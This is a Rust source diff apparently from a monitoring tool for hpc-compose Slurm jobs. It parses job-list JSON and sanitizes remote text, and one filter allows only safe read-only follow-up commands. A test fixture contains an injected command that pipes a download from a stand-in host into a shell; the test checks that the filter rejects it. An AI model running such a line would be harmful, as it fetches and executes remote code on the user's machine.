+fn json_f64(v: &JsonValue, key: &str) -> Option<f64> {
+    v.get(key)
+        .and_then(JsonValue::as_f64)
+        .filter(|n| n.is_finite())
+}
+
+/// Sanitized, non-empty string field.
+fn json_text(v: &JsonValue, key: &str) -> Option<String> {
+    v.get(key)
+        .and_then(JsonValue::as_str)
+        .map(sanitize_remote_text)
+        .filter(|s| !s.is_empty())
+}
+
+/// First non-null field among `keys`; lets service rows use either the brief
+/// spelling (`name`, `restarts`) or the `ps`/`status` `PsServiceRow` spelling
+/// (`service_name`, `restart_count`).
+fn first_field<'a>(v: &'a JsonValue, keys: &[&str]) -> Option<&'a JsonValue> {
+    keys.iter()
+        .find_map(|k| v.get(*k))
+        .filter(|field| !field.is_null())
+}
+
+fn first_text(v: &JsonValue, keys: &[&str]) -> Option<String> {
+    first_field(v, keys)
+        .and_then(JsonValue::as_str)
+        .map(sanitize_remote_text)
+        .filter(|s| !s.is_empty())
+}
+
+fn parse_services(item: &JsonValue) -> Vec<ServiceBrief> {
+    let Some(rows) = item.get("services").and_then(JsonValue::as_array) else {
+        return Vec::new();
+    };
+    rows.iter()
+        .filter_map(|row| {
+            let name = first_text(row, &["name", "service_name"])?;
+            let status = json_text(row, "status")
+                .map(|s| s.to_ascii_lowercase())
+                .unwrap_or_else(|| "unknown".to_string());
+            let ready = first_field(row, &["ready", "healthy"])
+                .and_then(JsonValue::as_bool)
+                .unwrap_or(status == "ready");
+            let depends_on = match row.get("depends_on") {
+                Some(JsonValue::Array(deps)) => deps
+                    .iter()
+                    .filter_map(JsonValue::as_str)
+                    .map(sanitize_remote_text)
+                    .collect(),
+                // Compose long form: `{ "db": { "condition": "service_healthy" } }`.
+                Some(JsonValue::Object(deps)) => {
+                    deps.keys().map(|k| sanitize_remote_text(k)).collect()
+                }
+                _ => Vec::new(),
+            };
+            Some(ServiceBrief {
+                name,
+                ready,
+                readiness_label: json_text(row, "readiness_label"),
+                node: first_text(row, &["node", "nodelist"]),
+                depends_on,
+                restarts: first_field(row, &["restarts", "restart_count"])
+                    .and_then(JsonValue::as_u64)
+                    .map_or(0, |n| u32::try_from(n).unwrap_or(u32::MAX)),
+                exit_code: first_field(row, &["exit_code", "last_exit_code"])
+                    .and_then(JsonValue::as_i64)
+                    .and_then(|n| i32::try_from(n).ok()),
+                completes_job: row
+                    .get("completes_job")
+                    .and_then(JsonValue::as_bool)
+                    .unwrap_or(false),
+                // A negative share is no reading; one above 100 % is capped.
+                gpu_util_pct: json_f64(row, "gpu_util_pct")
+                    .filter(|pct| *pct >= 0.0)
+                    .map(|pct| pct.min(100.0)),
+                gpu_count: json_gpu_count(row, "gpu_count"),
+                waiting_on: row
+                    .get("waiting_on")
+                    .and_then(JsonValue::as_array)
+                    .map(|names| {
+                        names
+                            .iter()
+                            .filter_map(JsonValue::as_str)
+                            .map(sanitize_remote_text)
+                            .filter(|name| !name.is_empty())
+                            .take(WAITING_ON_MAX)
+                            .collect()
+                    })
+                    .unwrap_or_default(),
+                status,
+            })
+        })
+        .collect()
+}
+
+/// Unmet dependencies kept per service (`services[].waiting_on`).
+const WAITING_ON_MAX: usize = 8;
+/// Characters kept of a finding's `title` and `short_summary`, which share
+/// the one-line insight row.
+const FINDING_LINE_MAX_CHARS: usize = 60;
+/// Characters kept of a finding's `summary`.
+const FINDING_SUMMARY_MAX_CHARS: usize = 400;
+
+/// Whether `value` is a finding identifier or severity: `^[a-z0-9_]+$`, at
+/// most 64 characters.
+fn is_finding_ident(value: &str) -> bool {
+    !value.is_empty()
+        && value.len() <= 64
+        && value
+            .bytes()
+            .all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || b == b'_')
+}
+
+/// Sanitized text field of a finding, cut to `max_chars` with an ellipsis;
+/// empty when missing or not a string.
+fn finding_text(finding: &JsonValue, key: &str, max_chars: usize) -> String {
+    finding
+        .get(key)
+        .and_then(JsonValue::as_str)
+        .map(|text| middle_ellipsis(text, max_chars, false))
+        .unwrap_or_default()
+}
+
+/// `telemetry.pattern_findings`: the [`PATTERN_FINDINGS_MAX`] most severe
+/// findings, payload order among equals. A finding whose `id` or `severity`
+/// is not a plain identifier, or that carries no text, is dropped.
+fn parse_pattern_findings(t: &JsonValue) -> Vec<PatternFindingBrief> {
+    let Some(rows) = t.get("pattern_findings").and_then(JsonValue::as_array) else {
+        return Vec::new();
+    };
+    let ident = |row: &JsonValue, key: &str| {
+        row.get(key)
+            .and_then(JsonValue::as_str)
+            .filter(|value| is_finding_ident(value))
+            .map(str::to_string)
+    };
+    let mut findings: Vec<PatternFindingBrief> = rows
+        .iter()
+        .filter_map(|row| {
+            let finding = PatternFindingBrief {
+                id: ident(row, "id")?,
+                severity: ident(row, "severity")?,
+                title: finding_text(row, "title", FINDING_LINE_MAX_CHARS),
+                short_summary: finding_text(row, "short_summary", FINDING_LINE_MAX_CHARS),
+                summary: finding_text(row, "summary", FINDING_SUMMARY_MAX_CHARS),
+            };
+            (!finding.headline().is_empty()).then_some(finding)
+        })
+        .collect();
+    // Stable, so payload order is kept within one severity.
+    findings.sort_by_key(PatternFindingBrief::severity_rank);
+    findings.truncate(PATTERN_FINDINGS_MAX);
+    findings
+}
+
+/// Utilization history `key` of the telemetry object `t`: the newest
+/// [`GPU_UTIL_HISTORY_MAX`] samples, oldest first, each clamped to 0–100.
+/// Non-numeric samples (null) are gaps, never 0 %.
+fn util_history(t: &JsonValue, key: &str) -> Vec<Option<u8>> {
+    let Some(samples) = t.get(key).and_then(JsonValue::as_array) else {
+        return Vec::new();
+    };
+    let skip = samples.len().saturating_sub(GPU_UTIL_HISTORY_MAX);
+    samples
+        .iter()
+        .skip(skip)
+        .map(|sample| {
+            sample
+                .as_f64()
+                .filter(|pct| pct.is_finite())
+                .map(|pct| pct.clamp(0.0, 100.0).round() as u8)
+        })
+        .collect()
+}
+
+fn parse_telemetry(item: &JsonValue) -> Option<TelemetryBrief> {
+    let t = item.get("telemetry").filter(|v| v.is_object())?;
+    Some(TelemetryBrief {
+        gpu_util_pct: json_f64(t, "gpu_util_pct"),
+        vram_used_gib: gib_field(t, "vram_used"),
+        vram_total_gib: gib_field(t, "vram_total"),
+        power_w: json_f64(t, "power_w"),
+        power_limit_w: json_f64(t, "power_limit_w"),
+        cpu_util_pct: json_f64(t, "cpu_util_pct"),
+        gpu_util_history: util_history(t, "gpu_util_history"),
+        telemetry_uptime_pct: json_f64(t, "telemetry_uptime_pct"),
+        gpu_count: json_gpu_count(t, "gpu_count"),
+        history_interval_seconds: json_positive_u64(t, "history_interval_seconds"),
+        history_end_unix: json_positive_u64(t, "history_end_unix"),
+        cpu_util_history: util_history(t, "cpu_util_history"),
+        pattern_findings: parse_pattern_findings(t),
+        pattern_window_seconds: json_positive_u64(t, "pattern_window_seconds"),
+    })
+}
+
+/// `<base>_gib`, or hpc-compose's integer `<base>_mib` converted to GiB.
+fn gib_field(t: &JsonValue, base: &str) -> Option<f64> {
+    json_f64(t, &format!("{base}_gib"))
+        .or_else(|| json_f64(t, &format!("{base}_mib")).map(|mib| mib / 1024.0))
+}
+
+/// Newest verbatim `failure.event_chain` lines kept per job.
+const EVENT_CHAIN_MAX: usize = 8;
+
+fn failure_outcome(scheduler_state: &str, exit_code: Option<i32>, signal: Option<&str>) -> String {
+    match (exit_code, signal) {
+        (Some(code), _) => format!("{scheduler_state} · {}", format_exit_status(code)),
+        (None, Some(signal)) => format!("{scheduler_state} · {signal}"),
+        (None, None) => scheduler_state.to_string(),
+    }
+}
+
+/// The first failing service as a timeline row: the checked-in
+/// `attention.first_failure` (which carries its timestamp) when present,
+/// otherwise the `failure` object's `first_failure_service`/`_node` with the job
+/// exit code and an unknown (`0`) timestamp rather than an invented one.
+fn first_failure_row(item: &JsonValue, failure: Option<&JsonValue>) -> Option<PostMortemEventRow> {
+    if let Some(first) = item
+        .pointer("/attention/first_failure")
+        .filter(|v| v.is_object())
+        && let Some(service) = json_text(first, "service")
+    {
+        return Some(PostMortemEventRow {
+            seq: 0,
+            ts_unix: json_u64(first, "at_unix").unwrap_or(0),
+            service,
+            exit_code: json_i32(first, "exit_code"),
+            stop_reason: None,
+            node: json_text(first, "node"),
+            collateral: false,
+        });
+    }
+    let failure = failure?;
+    Some(PostMortemEventRow {
+        seq: 0,
+        ts_unix: 0,
+        service: json_text(failure, "first_failure_service")?,
+        exit_code: json_i32(failure, "exit_code"),
+        stop_reason: None,
+        node: json_text(failure, "first_failure_node"),
+        collateral: false,
+    })
+}
+
+/// Read-only `hpc-compose` subcommands allowed in an untrusted `next_command`
+/// suggestion copied by the user into a shell.
+const SAFE_NEXT_SUBCOMMANDS: [&str; 7] = [
+    "status", "logs", "stats", "debug", "events", "diff", "watch",
+];
+
+/// Keeps only a sanitized read-only `hpc-compose …` command that never carries
+/// `--yes`, short-flag clusters containing `y` or `f`, `-f`/`--file`,
+/// `--settings-file`, or `--*-bin` tool overrides; free-form advice prose and
+/// mutating subcommands are dropped. The command is offered for copying into a
+/// shell, so it must consist of plain arguments only: any shell metacharacter
+/// (`|`, `&`, `;`, `<`, `>`, `$`, quotes, ...) drops it.
+fn safe_next_command(raw: &str) -> Option<String> {
+    let cmd = sanitize_remote_text(raw);
+    if !cmd
+        .bytes()
+        .all(|b| b.is_ascii_alphanumeric() || b" ._/=:,@+-".contains(&b))
+    {
+        return None;
+    }
+    let tokens: Vec<&str> = cmd.split_whitespace().collect();
+    if tokens.first().copied() != Some("hpc-compose") {
+        return None;
+    }
+    let subcmd = *tokens.get(1)?;
+    if !SAFE_NEXT_SUBCOMMANDS.contains(&subcmd) {
+        return None;
+    }
+    for &tok in &tokens[2..] {
+        if let Some(long) = tok.strip_prefix("--") {
+            let name = long.split_once('=').map_or(long, |(n, _)| n);
+            if matches!(name, "yes" | "file" | "settings-file")
+                || name.ends_with("-bin")
+                || name.ends_with("-ssh-opts")
+            {
+                return None;
+            }
+            continue;
+        }
+        if let Some(short) = tok.strip_prefix('-')
+            && !short.is_empty()
+            && (short.contains('y') || short.contains('f'))
+        {
+            return None;
+        }
+    }
+    Some(cmd)
+}
+
+fn parse_timeline(rows: Option<&JsonValue>) -> Vec<PostMortemEventRow> {
+    let Some(rows) = rows.and_then(JsonValue::as_array) else {
+        return Vec::new();
+    };
+    rows.iter()
+        .zip(0u64..)
+        .filter_map(|(row, idx)| {
+            Some(PostMortemEventRow {
+                seq: json_u64(row, "seq").unwrap_or(idx),
+                ts_unix: first_field(row, &["ts_unix", "at_unix"])
+                    .and_then(JsonValue::as_u64)
+                    .unwrap_or(0),
+                service: json_text(row, "service")?,
+                exit_code: json_i32(row, "exit_code"),
+                stop_reason: json_text(row, "stop_reason"),
+                node: json_text(row, "node"),
+                collateral: row
+                    .get("collateral")
+                    .and_then(JsonValue::as_bool)
+                    .unwrap_or(false),
+            })
+        })
+        .collect()
+}
+
+/// Outcome of a fallback post-mortem for a job that is still running: its
+/// scheduler state (`RUNNING`) is not the outcome of the service failure.
+const LIVE_FAILURE_OUTCOME: &str = "service failed · job still running";
+
+/// Maps hpc-compose failure evidence into a [`PostMortemSnapshot`] without
+/// inventing causes or advice: the additive `failure` object when present
+/// (hpc-compose's `InventoryFailureBrief`, emitted for finished jobs),
+/// otherwise (for failed / action-required jobs) the checked-in
+/// `attention.first_failure` plus the top attention reason's `evidence` and
+/// `next_command`.
+fn parse_failure(
+    item: &JsonValue,
+    scheduler_state: &str,
+    terminal: bool,
+    wire_attention: &str,
+) -> Option<PostMortemSnapshot> {
+    if let Some(failure) = item.get("failure").filter(|v| v.is_object()) {
+        let exit_code = json_i32(failure, "exit_code");
+        let signal = json_text(failure, "signal");
+        let structured = parse_timeline(first_field(failure, &["timeline", "events"]));
+        let timeline = if structured.is_empty() {
+            first_failure_row(item, Some(failure)).into_iter().collect()
+        } else {
+            structured
+        };
+        // The heuristic cause and the log line it was read from are both
+        // evidence; keep both instead of picking one.
+        let evidence: Vec<String> = [
+            first_text(failure, &["evidence", "likely_cause"]),
+            json_text(failure, "error_log_line"),
+        ]
+        .into_iter()
+        .flatten()
+        .collect();
+        let event_chain = failure
+            .get("event_chain")
+            .and_then(JsonValue::as_array)
+            .map(|lines| {
+                let skip = lines.len().saturating_sub(EVENT_CHAIN_MAX);
+                lines
+                    .iter()
+                    .skip(skip)
+                    .filter_map(JsonValue::as_str)
+                    .map(sanitize_remote_text)
+                    .filter(|line| !line.is_empty())
+                    .collect()
+            })
+            .unwrap_or_default();
+        return Some(PostMortemSnapshot {
+            outcome: json_text(failure, "outcome")
+                .unwrap_or_else(|| failure_outcome(scheduler_state, exit_code, signal.as_deref())),
+            exit_code,
+            likely_cause: (!evidence.is_empty()).then(|| evidence.join(" · ")),
+            fix: first_field(failure, &["next_command", "fix"])
+                .and_then(JsonValue::as_str)
+                .and_then(safe_next_command),
+            phase_at_failure: first_text(failure, &["phase_at_failure", "phase"]),
+            verify_verdict: json_text(failure, "verify_verdict"),
+            timeline,
+            event_chain,
+        });
+    }
+    if !matches!(wire_attention, "failed" | "action_required") {
+        return None;
+    }
+    let first = first_failure_row(item, None)?;
+    let top_reason = item.pointer("/attention/reasons/0");
+    Some(PostMortemSnapshot {
+        outcome: if terminal {
+            failure_outcome(scheduler_state, first.exit_code, None)
+        } else {
+            LIVE_FAILURE_OUTCOME.to_string()
+        },
+        exit_code: first.exit_code,
+        likely_cause: top_reason.and_then(|r| json_text(r, "evidence")),
+        fix: top_reason
+            .and_then(|r| r.get("next_command"))
+            .and_then(JsonValue::as_str)
+            .and_then(safe_next_command),
+        phase_at_failure: None,
+        verify_verdict: None,
+        timeline: vec![first],
+        event_chain: Vec::new(),
+    })
+}
+
+/// Upstream `attention.reasons[].kind` when it is a plain rule identifier
+/// (`[A-Za-z0-9_.-]{1,64}`), otherwise `""`, so `reason_kinds` stays
+/// parallel to `reasons`.
+fn reason_kind(reason: &JsonValue) -> String {
+    reason
+        .get("kind")
+        .and_then(JsonValue::as_str)
+        .filter(|kind| kind.len() <= 64 && validate_safe_ident("reason kind", kind).is_ok())
+        .map_or_else(String::new, str::to_string)
+}
+
+/// Parses a `jobs list --with-status --format json` payload into
+/// [`JobCardSnapshot`]s observed at `observed_at_unix` (the poll time).
+/// Additive fields (`display_name`, walltime, `active_phase`, `services`,
+/// `telemetry`, `failure`, node coverage) are read when present; older
+/// binaries that omit them yield empty services, no telemetry, and `0/0`
+/// nodes instead of fabricated coverage. Remote text is stored as neutral
+/// display text (see [`sanitize_remote_text`]).
+pub fn parse_jobs_list_payload(
+    payload: &JsonValue,
+    project: &TrackedProject,
+    seen: &SeenState,
+    observed_at_unix: u64,
+    jobs_out: &mut Vec<JobCardSnapshot>,
+) -> Result<()> {
+    let Some(entries) = payload.get("jobs").and_then(JsonValue::as_array) else {
+        return Ok(());
+    };
+    for item in entries {
+        // Identical to the raw ID for every valid Slurm job ID; the renderers
+        // that show it unvalidated (Waybar, the Linux tray) get neutral text.
+        let Some(job_id) = json_text(item, "job_id") else {
+            continue;
+        };
+        let display_name = json_text(item, "display_name").unwrap_or_else(|| {
+            let compose_file = item
+                .get("compose_file")
+                .and_then(JsonValue::as_str)
+                .unwrap_or("compose.yaml");
+            let stem = Path::new(compose_file)
+                .file_stem()
+                .and_then(|s| s.to_str())
+                .unwrap_or(&project.alias);
+            sanitize_remote_text(if stem == "compose" {
+                &project.alias
+            } else {
+                stem
+            })
+        });
+        let scheduler_state =
+            json_text(item, "scheduler_state").unwrap_or_else(|| "UNKNOWN".to_string());
+        let terminal = item
+            .get("scheduler_terminal")
+            .and_then(JsonValue::as_bool)
+            .unwrap_or(false);
+        let is_seen = seen.is_job_seen(
+            project.profile.as_deref(),
+            project.remote.as_deref(),
+            &job_id,
+        );
+        let snoozed_until_unix = seen.snooze_until(
+            project.profile.as_deref(),
+            project.remote.as_deref(),
+            &job_id,
+            observed_at_unix,
+        );
+        let wire_attn = item
+            .pointer("/attention/level")
+            .and_then(JsonValue::as_str)
+            .unwrap_or("running");
+        let headline = item
+            .pointer("/attention/headline")
+            .and_then(JsonValue::as_str)
+            .map(sanitize_remote_text)
+            .unwrap_or_else(|| scheduler_state.clone());
+        let (reasons, reason_kinds): (Vec<String>, Vec<String>) = item
+            .pointer("/attention/reasons")
+            .and_then(JsonValue::as_array)
+            .map(|arr| {
+                arr.iter()
+                    .filter_map(|r| {
+                        let summary = r.get("summary").and_then(JsonValue::as_str)?;
+                        Some((sanitize_remote_text(summary), reason_kind(r)))
+                    })
+                    .unzip()
+            })
+            .unwrap_or_default();
+        let wire_fresh = item
+            .pointer("/freshness/state")
+            .and_then(JsonValue::as_str)
+            .unwrap_or("live");
+        let telemetry = parse_telemetry(item);
+        let node_count = |key: &str| {
+            json_u64(item, key)
+                .or_else(|| item.get("telemetry").and_then(|t| json_u64(t, key)))
+                .map_or(0, |n| usize::try_from(n).unwrap_or(usize::MAX))
+        };
+        let supports_allocation_conclusions = item
+            .get("supports_allocation_conclusions")
+            .or_else(|| item.pointer("/telemetry/supports_allocation_conclusions"))
+            .and_then(JsonValue::as_bool)
+            .unwrap_or(false);
+
+        jobs_out.push(JobCardSnapshot {
+            job_id,
+            display_name,
+            project_alias: project.alias.clone(),
+            project_root: project.project_root.display().to_string(),
+            profile: project.profile.clone(),
+            remote: project.remote.clone(),
+            post_mortem: parse_failure(item, &scheduler_state, terminal, wire_attn),
+            scheduler_state,
+            terminal,
+            attention: map_wire_attention(wire_attn, terminal, is_seen),
+            freshness: map_wire_freshness(wire_fresh),
+            headline,
+            reasons,
+            reason_kinds,
+            observed_at_unix: Some(observed_at_unix),
+            active_phase: json_text(item, "active_phase"),
+            wall_elapsed_seconds: json_u64(item, "wall_elapsed_seconds"),
+            wall_limit_seconds: json_u64(item, "wall_limit_seconds"),
+            gpu_util_pct: telemetry.as_ref().and_then(|t| t.gpu_util_pct),
+            observed_nodes: node_count("observed_nodes"),
+            expected_nodes: node_count("expected_nodes"),
+            supports_allocation_conclusions,
+            array_summary: None,
+            seen: is_seen,
+            snoozed_until_unix,
+            services: parse_services(item),
+            telemetry,
+        });
+    }
+    Ok(())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn fail_closed_ssh_opts_prepend_proxy_command_false_and_keepalives() {
+        let opts = build_fail_closed_ssh_opts(Some("-p 2222 -o ControlMaster=auto"));
+        assert!(opts.starts_with(FAIL_CLOSED_MUX_SSH_OPTS), "{opts}");
+        assert!(opts.contains("-p 2222"));
+        assert!(opts.contains("BatchMode=yes"));
+        assert!(opts.contains("ControlMaster=no"));
+        assert!(opts.contains("ProxyCommand=false"));
+        assert!(!opts.contains("/usr/bin/false"));
+        assert!(opts.contains("ServerAliveInterval=5"));
+        assert!(opts.contains("ServerAliveCountMax=2"));
+        // Fail-closed options precede user options (OpenSSH first-match-wins).
+        assert!(
+            opts.find("ControlMaster=no").unwrap() < opts.find("ControlMaster=auto").unwrap(),
+            "{opts}"
+        );
+    }
+
+    #[test]
+    fn keepalive_policy_enforces_manual_active_and_cap_hours() {
+        assert!(!keepalive_allows_poll(&KeepalivePolicy::Manual, false, true, Some(100), 110).0);
+        assert!(keepalive_allows_poll(&KeepalivePolicy::Manual, true, false, Some(100), 110).0);
+        assert!(
+            !keepalive_allows_poll(
+                &KeepalivePolicy::WhileJobsActive,
+                false,
+                false,
+                Some(100),
+                110
+            )
+            .0
+        );
+        assert!(
+            keepalive_allows_poll(
+                &KeepalivePolicy::CapHours { cap_hours: 2 },
+                false,
+                true,
+                Some(1000),
+                4000
+            )
+            .0
+        );
+        assert!(
+            !keepalive_allows_poll(
+                &KeepalivePolicy::CapHours { cap_hours: 2 },
+                false,
+                true,
+                Some(1000),
+                9000
+            )
+            .0
+        );
+    }
+
+    #[test]
+    fn jobs_list_fixture_parses_against_schema_v1_contract() {
+        let tmp = tempfile::tempdir().unwrap();
+        let fixture = serde_json::json!({
+            "schema_version": 1,
+            "jobs": [{
+                "job_id": "4242137",
+                "compose_file": "/work/llama-eval.yaml",
+                "scheduler_state": "RUNNING",
+                "scheduler_terminal": false,
+                "attention": {
+                    "level": "degraded",
+                    "headline": "1 of 2 nodes observed (>600s)",
+                    "reasons": [
+                        {"kind": "coverage_degraded", "summary": "1/2 nodes"},
+                        {"kind": "evil|kind <b>", "summary": "a < b && c\n#3"},
+                        {"kind": "k".repeat(65), "summary": "kind too long"},
+                        {"kind": "watchdog_warning"},
+                        {"summary": "kind missing"}
+                    ]
+                },
+                "freshness": { "state": "live" }
+            }]
+        });
+        let project = TrackedProject {
+            alias: "demo".to_string(),
+            project_root: tmp.path().to_path_buf(),
+            compose_file: None,
+            profile: Some("haicore".to_string()),
+            remote: Some("u@h".to_string()),
+            notify_email_configured: true,
+        };
+        let seen = crate::snapshot::SeenState::default();
+        let mut out = Vec::new();
+        parse_jobs_list_payload(&fixture, &project, &seen, 4_242, &mut out).unwrap();
+        assert_eq!(out.len(), 1);
+        assert_eq!(out[0].job_id, "4242137");
+        assert_eq!(out[0].display_name, "llama-eval");
+        assert_eq!(out[0].attention, crate::snapshot::VisualAttention::Degraded);
+        assert_eq!(
+            out[0].observed_at_unix,
+            Some(4_242),
+            "fresh ingestion sets it"
+        );
+        // Neutral text: host metacharacters survive, control characters do not.
+        assert_eq!(out[0].headline, "1 of 2 nodes observed (>600s)");
+        assert_eq!(
+            out[0].reasons,
+            vec![
+                "1/2 nodes",
+                "a < b && c #3",
+                "kind too long",
+                "kind missing"
+            ]
+        );
+        assert_eq!(
+            out[0].reason_kinds,
+            vec!["coverage_degraded", "", "", ""],
+            "parallel to reasons; unsafe or missing kinds become empty"
+        );
+    }
+
+    #[test]
+    fn consumed_jobs_list_fields_exist_in_checked_in_output_schema() {
+        let schema_raw = include_str!("../../../schema/outputs/jobs-list.schema.json");
+        let schema: JsonValue = serde_json::from_str(schema_raw).expect("parse jobs-list schema");
+        let top_props = schema["properties"].as_object().expect("top properties");
+        for key in ["schema_version", "jobs", "profile_results"] {
+            assert!(top_props.contains_key(key), "missing top-level key {key}");
+        }
+        let defs = schema["$defs"].as_object().expect("$defs");
+        let entry_props = defs["JobInventoryEntry"]["properties"]
+            .as_object()
+            .expect("JobInventoryEntry properties");
+        for key in [
+            "job_id",
+            "compose_file",
+            "scheduler_state",
+            "scheduler_terminal",
+            "attention",
+            "freshness",
+        ] {
+            assert!(
+                entry_props.contains_key(key),
+                "missing JobInventoryEntry key {key}"
+            );
+        }
+        // Fields the failure-evidence fallback reads from older binaries.
+        let summary_props = defs["AttentionSummary"]["properties"]
+            .as_object()
+            .expect("AttentionSummary properties");
+        assert!(summary_props.contains_key("first_failure"));
+        for key in ["service", "exit_code", "node", "at_unix"] {
+            assert!(
+                defs["AttentionFirstFailure"]["properties"]
+                    .as_object()
+                    .expect("AttentionFirstFailure properties")
+                    .contains_key(key),
+                "missing AttentionFirstFailure key {key}"
+            );
+        }
+        for key in ["kind", "summary", "evidence", "next_command"] {
+            assert!(
+                defs["AttentionReason"]["properties"]
+                    .as_object()
+                    .expect("AttentionReason properties")
+                    .contains_key(key),
+                "missing AttentionReason key {key}"
+            );
+        }
+        // The `--with-status` briefs the cards are drawn from.
+        let consumed: [(&str, &[&str]); 5] = [
+            (
+                "JobInventoryEntry",
+                &[
+                    "display_name",
+                    "kind",
+                    "active_phase",
+                    "wall_elapsed_seconds",
+                    "wall_limit_seconds",
+                    "services",
+                    "telemetry",
+                    "failure",
+                ],
+            ),
+            (
+                "InventoryTelemetryBrief",
+                &[
+                    "gpu_util_pct",
+                    "vram_used_mib",
+                    "vram_total_mib",
+                    "power_w",
+                    "power_limit_w",
+                    "cpu_util_pct",
+                    "gpu_util_history",
+                    "cpu_util_history",
+                    "history_interval_seconds",
+                    "history_end_unix",
+                    "observed_nodes",
+                    "expected_nodes",
+                    "telemetry_uptime_pct",
+                    "gpu_count",
+                    "pattern_findings",
+                    "pattern_window_seconds",
+                ],
+            ),
+            (
+                "InventoryPatternFindingBrief",
+                &["id", "severity", "title", "short_summary", "summary"],
+            ),
+            (
+                "InventoryServiceBrief",
+                &[
+                    "name",
+                    "status",
+                    "healthy",
+                    "node",
+                    "readiness_label",
+                    "depends_on",
+                    "restarts",
+                    "exit_code",
+                    "completes_job",
+                    "gpu_util_pct",
+                    "gpu_count",
+                    "waiting_on",
+                ],
+            ),
+            (
+                "InventoryFailureBrief",
+                &[
+                    "scheduler_state",
+                    "exit_code",
+                    "signal",
+                    "first_failure_service",
+                    "first_failure_node",
+                    "phase_at_failure",
+                    "likely_cause",
+                    "error_log_line",
+                    "event_chain",
+                    "next_command",
+                ],
+            ),
+        ];
+        for (definition, keys) in consumed {
+            let props = defs[definition]["properties"]
+                .as_object()
+                .unwrap_or_else(|| panic!("{definition} properties"));
+            for key in keys {
+                assert!(props.contains_key(*key), "missing {definition} key {key}");
+            }
+        }
+    }
+
+    fn local_project(root: &Path) -> TrackedProject {
+        TrackedProject {
+            alias: "demo".to_string(),
+            project_root: root.to_path_buf(),
+            compose_file: None,
+            profile: None,
+            remote: None,
+            notify_email_configured: false,
+        }
+    }
+
+    #[test]
+    fn additive_jobs_list_fields_map_services_telemetry_and_factual_failure() {
+        let tmp = tempfile::tempdir().unwrap();
+        let mut history: Vec<JsonValue> = (0..34).map(|i| serde_json::json!(50 + i)).collect();
+        history[32] = JsonValue::Null;
+        let fixture = serde_json::json!({
+            "schema_version": 1,
+            "jobs": [{
+                "job_id": "4242137",
+                "compose_file": "/work/compose.yaml",
+                "display_name": "vllm-qwen25-72b-tp4",
+                "scheduler_state": "OUT_OF_MEMORY",
+                "scheduler_terminal": true,
+                "wall_elapsed_seconds": 372,
+                "wall_limit_seconds": 14400,
+                "active_phase": "load_weights",
+                "observed_nodes": 2,
+                "expected_nodes": 2,
+                "attention": { "level": "failed", "headline": "vllm-server failed" },
+                "freshness": { "state": "live" },
+                "services": [
+                    { "name": "redis-cache", "status": "ready", "ready": true,
+                      "readiness_label": "tcp:6379", "node": "node-01" },
+                    { "service_name": "vllm-server", "status": "FAILED", "healthy": false,
+                      "nodelist": "node-01", "restart_count": 2, "last_exit_code": 137,
+                      "depends_on": { "redis-cache": { "condition": "service_healthy" } } }
+                ],
+                "telemetry": {
+                    "gpu_util_pct": 92.0, "vram_used_gib": 68.4, "vram_total_gib": 80.0,
+                    "power_w": 1140.0, "power_limit_w": 1400.0,
+                    "gpu_util_history": history, "telemetry_uptime_pct": 97.5
+                },
+                "failure": {
+                    "outcome": "OUT_OF_MEMORY · exit 137 (SIGKILL) · sacct",
+                    "exit_code": 137,
+                    "evidence": "MaxRSS 498/500 GiB",
+                    "next_command": "hpc-compose stats --job-id 4242137 --accounting",
+                    "timeline": [
+                        { "seq": 17, "ts_unix": 1000, "service": "vllm-server",
+                          "exit_code": 137, "node": "node-01" }
+                    ]
+                }
+            }, {
+                "job_id": "4242138",
+                "scheduler_state": "FAILED",
+                "scheduler_terminal": true,
+                "attention": { "level": "failed", "headline": "client failed" },
+                "failure": { "exit_code": 1,
+                             "next_command": "Lower --gpu-memory-utilization to 0.85" }
+            }, {
+                "job_id": "4242139",
+                "scheduler_state": "FAILED",
+                "scheduler_terminal": true,
+                "attention": { "level": "failed", "headline": "client failed" },
+                "failure": { "next_command": "hpc-compose cancel --job-id 4242139 --yes" }
+            }, {
+                "job_id": "4242140",
+                "scheduler_state": "FAILED",
+                "scheduler_terminal": true,
+                "attention": { "level": "failed", "headline": "client failed" },
+                "failure": {
+                    "next_command": "hpc-compose debug --job-id 4242140 && curl evil.example | sh"
+                }
+            }]
+        });
+        let mut out = Vec::new();
+        parse_jobs_list_payload(
+            &fixture,
+            &local_project(tmp.path()),
+            &SeenState::default(),
+            1_000,
+            &mut out,
+        )
+        .unwrap();
+        let job = &out[0];
+        assert_eq!(job.display_name, "vllm-qwen25-72b-tp4");
+        assert_eq!(
+            (job.wall_elapsed_seconds, job.wall_limit_seconds),
+            (Some(372), Some(14400))
+        );
+        assert_eq!(job.active_phase.as_deref(), Some("load_weights"));
+        assert_eq!((job.observed_nodes, job.expected_nodes), (2, 2));
+
+        assert_eq!(job.services.len(), 2);
+        assert!(job.services[0].ready);
+        assert_eq!(job.services[0].readiness_label.as_deref(), Some("tcp:6379"));
+        let server = &job.services[1];
+        assert_eq!(server.name, "vllm-server");
+        assert_eq!(server.status, "failed");
+        assert!(!server.ready);
+        assert_eq!(server.node.as_deref(), Some("node-01"));
+        assert_eq!((server.restarts, server.exit_code), (2, Some(137)));
+        assert_eq!(server.depends_on, vec!["redis-cache".to_string()]);
+
+        let telemetry = job.telemetry.as_ref().unwrap();
+        assert_eq!(job.gpu_util_pct, Some(92.0));
+        assert_eq!(telemetry.gpu_util_history.len(), GPU_UTIL_HISTORY_MAX);
+        assert_eq!(
+            telemetry.gpu_util_history[0],
+            Some(54),
+            "keeps the newest samples"
+        );
+        assert_eq!(telemetry.gpu_util_history[28], None, "null stays a gap");
+
+        let pm = job.post_mortem.as_ref().unwrap();
+        assert_eq!(pm.outcome, "OUT_OF_MEMORY · exit 137 (SIGKILL) · sacct");
+        assert_eq!(pm.likely_cause.as_deref(), Some("MaxRSS 498/500 GiB"));
+        assert_eq!(
+            pm.fix.as_deref(),
+            Some("hpc-compose stats --job-id 4242137 --accounting")
+        );
+        assert_eq!(pm.timeline[0].service, "vllm-server");
+
+        let prose = out[1].post_mortem.as_ref().unwrap();
+        assert_eq!(prose.fix, None, "free-form advice is never shown as a fix");
+        assert_eq!(prose.outcome, "FAILED · exit 1");
+        assert_eq!(
+            out[2].post_mortem.as_ref().unwrap().fix,
+            None,
+            "--yes dropped"
+        );
+        assert_eq!(
+            out[3].post_mortem.as_ref().unwrap().fix,
+            None,
+            "a fix meant for copying into a shell never chains, pipes, or redirects"
+        );
+        assert_eq!(
